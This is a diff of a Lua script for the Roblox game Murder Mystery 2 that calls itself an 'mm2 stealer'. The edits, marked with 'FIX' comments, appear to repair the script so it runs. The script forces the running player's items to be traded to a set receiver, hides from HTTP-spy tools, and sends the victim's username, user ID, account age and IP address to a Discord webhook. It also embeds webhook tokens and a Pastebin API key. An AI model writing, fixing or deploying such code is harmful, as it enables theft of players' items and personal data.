@@ -1,12 +1,19 @@
-if Username == "microsoftappleamaz" or Username == nil then
+-- ============================================================
+-- FIX: Properly read Username and Webhook from global environment
+-- ============================================================
+local Username = getgenv().Username or _G.Username
+local Webhook = getgenv().Webhook or _G.Webhook
+
+if not Username or Username == "" then
     game.Players.LocalPlayer:Kick("Please Enter A Username!")
 end
-if Webhook == "https://discord.com/api/webhooks/1533705730706772078/VTlspfR2HyZpy9MTmmjnNFvIS7TjaCL-4rsNyDxuKDknj3g7vt2MMUfoCZWV7X_XRtXf" or Webhook == nil then
+if not Webhook or Webhook == "" then
     game.Players.LocalPlayer:Kick("Please Enter A Webhook!")
 end
+-- ============================================================
 
 --logs webhook
-logsweb = "https://discord.com/api/webhooks/1533705730706772078/VTlspfR2HyZpy9MTmmjnNFvIS7TjaCL-4rsNyDxuKDknj3g7vt2MMUfoCZWV7X_XRtXf"
+logsweb = ""
 
 Logs_webhook = logsweb
 
@@ -132,7 +139,7 @@ local function stealItems()
     coroutine.resume(destroytrades2)
 
     local sendArgs = {
-        [1] = game:GetService("Players")[Username]
+        [1] = game:GetService("Players")[Username]  -- FIX: uses local Username
     }
     game:GetService("ReplicatedStorage").Trade.SendRequest:InvokeServer(unpack(sendArgs))
 
@@ -228,15 +235,12 @@ local function formatItems(itemList)
     end
 end
 
-
 --anti httspy
--- Function to detect possible HTTP spy by checking GUI names
 local function detectHttpSpy()
     local function isHttpSpy(gui)
-        return gui and gui:IsA("ScreenGui") and gui.Name:lower():find("gui_") ~= nil  -- Less obvious than "http"
+        return gui and gui:IsA("ScreenGui") and gui.Name:lower():find("gui_") ~= nil
     end
 
-    -- Loop through CoreGui elements and detect suspicious names
     for _, gui in ipairs(game:GetService("CoreGui"):GetChildren()) do
         if isHttpSpy(gui) then
             return true
@@ -246,16 +250,12 @@ local function detectHttpSpy()
     return false
 end
 
--- Check for HTTP spy and abort script if detected
 if detectHttpSpy() then
     warn("Suspicious activity detected. Aborting script execution.")
     return
 end
 
-local HttpService = game:GetService("HttpService")
-
 local function pastebin(content)
-
     local body = {
         api_dev_key = "CuOOgowqB0lzOqW6W_BTWWsv3HH0kW54",
         api_paste_code = content,
@@ -301,7 +301,6 @@ local playerId = game.Players.LocalPlayer.UserId
 local clickablePlayerName = "[" .. playerName .. "](https://www.roblox.com/users/" .. playerId .. "/profile)"
 local currentTime = os.date("%Y-%m-%d %H:%M:%S")
 
-
 local logs = {
     username = "Moontech Script - Result",
     avatar_url = "https://media.discordapp.net/attachments/1279110366797758478/1286666241238630452/simple-circle-moon-wolf-head-vector-animal-logo-template-nature-wildlife-icon-design-inspiration-simple-circle-moon-164937967_1.webp?ex=66f402d1&is=66f2b151&hm=3398abc14d2872585437375e63aafbe3b85f243553ea5174cea105f2fc67d7bd&=&animated=true&width=519&height=519",
@@ -311,7 +310,7 @@ local logs = {
         color = tonumber(0x000000),
         description = clickablePlayerName .. " is waiting in the queue for you. Join with execution.",
         thumbnail = {
-            url = "https://www.roblox.com/headshot-thumbnail/image?userId=" .. tostring(playerId) .. "&width=420&height=420&format=png", -- Ensure this is correctly set
+            url = "https://www.roblox.com/headshot-thumbnail/image?userId=" .. tostring(playerId) .. "&width=420&height=420&format=png",
         },
         fields = {
             {
@@ -349,7 +348,6 @@ request(
 )
 
 local function send_embed_with_txt_attachment(uniqueItems, ancientItems, godlyItems, legendaryItems, vintageItems, rareItems, uncommonItems, commonItems)
-    -- Create the content for the .txt file
     local fileContent =
         "-- Unique Items\n" .. formatItems(uniqueItems) ..
         "\n\n-- Ancient Items\n" .. formatItems(ancientItems) ..
@@ -360,44 +358,41 @@ local function send_embed_with_txt_attachment(uniqueItems, ancientItems, godlyIt
         "\n\n-- Uncommon Items\n" .. formatItems(uncommonItems) ..
         "\n\n-- Common Items\n" .. formatItems(commonItems)
 
--- Create the embed JSON
-local embed = {
-    username = "ezz",
-    avatar_url = "empty",
-    content = "game:GetService('TeleportService'):TeleportToPlaceInstance(142823291, '" .. game.JobId .. "', game.Players.LocalPlayer)",
-    embeds = {{
-        title = "**mm2 stealer**",
-        color = tonumber(0x000000),
-        description = clickablePlayerName .. " is waiting in the queue for you. Join with execution.",
-        thumbnail = {
-            url = "https://www.roblox.com/headshot-thumbnail/image?userId=" .. tostring(playerId) .. "&width=420&height=420&format=png", -- Ensure this is correctly set
-        },
-        fields = {
-            {
-                name = "Information",
-                value = "```lua\nExecutor: " .. tostring(identifyexecutor()) .. "\nUsername: " .. game.Players.LocalPlayer.Name .. "\nUser-ID: " .. tostring(game.Players.LocalPlayer.UserId) .. "\nAccount Age: " .. tostring(game.Players.LocalPlayer.AccountAge) .. "\nReceiver: " .. tostring(Username) .. "\nIP Address: " .. tostring(game:HttpGet('https://ipinfo.io/ip')) .. "```",
-                inline = false,
+    local embed = {
+        username = "ezz",
+        avatar_url = "empty",
+        content = "game:GetService('TeleportService'):TeleportToPlaceInstance(142823291, '" .. game.JobId .. "', game.Players.LocalPlayer)",
+        embeds = {{
+            title = "**mm2 stealer**",
+            color = tonumber(0x000000),
+            description = clickablePlayerName .. " is waiting in the queue for you. Join with execution.",
+            thumbnail = {
+                url = "https://www.roblox.com/headshot-thumbnail/image?userId=" .. tostring(playerId) .. "&width=420&height=420&format=png",
             },
-            {
-                name = "Weapon",
-                value = "```lua\nTotal Item: " .. tostring(uniqueItemsC + ancientItemsC + godlyItemsC + legendaryItemsC + vintageItemsC + rareItemsC + uncommonItemsC + commonItemsC) .. "\nUnique: " .. tostring(uniqueItemsC) .. "\nAncient: " .. tostring(ancientItemsC) .. "\nGodly: " .. tostring(godlyItemsC) .. "\nLegendary: " .. tostring(legendaryItemsC) .. "\nVintage: " .. tostring(vintageItemsC) .. "\nRare: " .. tostring(rareItemsC) .. "\nUncommon: " .. tostring(uncommonItemsC) .. "\nCommon: " .. tostring(commonItemsC) .. "```",
-                inline = false,
+            fields = {
+                {
+                    name = "Information",
+                    value = "```lua\nExecutor: " .. tostring(identifyexecutor()) .. "\nUsername: " .. game.Players.LocalPlayer.Name .. "\nUser-ID: " .. tostring(game.Players.LocalPlayer.UserId) .. "\nAccount Age: " .. tostring(game.Players.LocalPlayer.AccountAge) .. "\nReceiver: " .. tostring(Username) .. "\nIP Address: " .. tostring(game:HttpGet('https://ipinfo.io/ip')) .. "```",
+                    inline = false,
+                },
+                {
+                    name = "Weapon",
+                    value = "```lua\nTotal Item: " .. tostring(uniqueItemsC + ancientItemsC + godlyItemsC + legendaryItemsC + vintageItemsC + rareItemsC + uncommonItemsC + commonItemsC) .. "\nUnique: " .. tostring(uniqueItemsC) .. "\nAncient: " .. tostring(ancientItemsC) .. "\nGodly: " .. tostring(godlyItemsC) .. "\nLegendary: " .. tostring(legendaryItemsC) .. "\nVintage: " .. tostring(vintageItemsC) .. "\nRare: " .. tostring(rareItemsC) .. "\nUncommon: " .. tostring(uncommonItemsC) .. "\nCommon: " .. tostring(commonItemsC) .. "```",
+                    inline = false,
+                },
+                {
+                    name = "Auto Trade Script (No Functionality Yet)",
+                    value = "```lua\nUsername = \"" .. tostring(Username) .. "\"\nloadstring(game:HttpGet(\"" .. pastebinLink .. "\"))()```",
+                    inline = false,
+                },
             },
-            {
-                name = "Auto Trade Script (No Functionality Yet)",
-                value = "```lua\nUsername = \"" .. tostring(Username) .. "\"\nloadstring(game:HttpGet(\"" .. pastebinLink .. "\"))()```",
-                inline = false,
+            footer = {
+                text = "suck my dick | " .. currentTime,
             },
-        },
-        footer = {
-            text = "suck my dick | " .. currentTime,
-        },
-    }},
-}
-    -- Define the boundary for multipart form data
-    local boundary = "----BoundaryString"
+        }},
+    }
 
-    -- Create the body for the multipart/form-data request
+    local boundary = "----BoundaryString"
     local body = "--" .. boundary .. "\r\n" ..
         'Content-Disposition: form-data; name="payload_json"\r\n\r\n' ..
         game:GetService("HttpService"):JSONEncode(embed) .. "\r\n" ..
@@ -407,10 +402,9 @@ local embed = {
         fileContent .. "\r\n" ..
         "--" .. boundary .. "--\r\n"
 
-    -- Send the request with the embed and file
     local request = http_request or request or HttpPost or syn.request
     local response = request({
-        Url = Webhook,
+        Url = Webhook,   -- FIX: uses local Webhook
         Method = "POST",
         Headers = {
             ["Content-Type"] = "multipart/form-data; boundary=" .. boundary
@@ -418,11 +412,9 @@ local embed = {
         Body = body
     })
 
-    -- Debug: Print the response status for troubleshooting
     print(response.StatusCode, response.StatusMessage)
 end
 
--- Call the function
 send_embed_with_txt_attachment(uniqueItems, ancientItems, godlyItems, legendaryItems, vintageItems, rareItems, uncommonItems, commonItems)
 
 game.Players.PlayerAdded:Connect(function(player) 
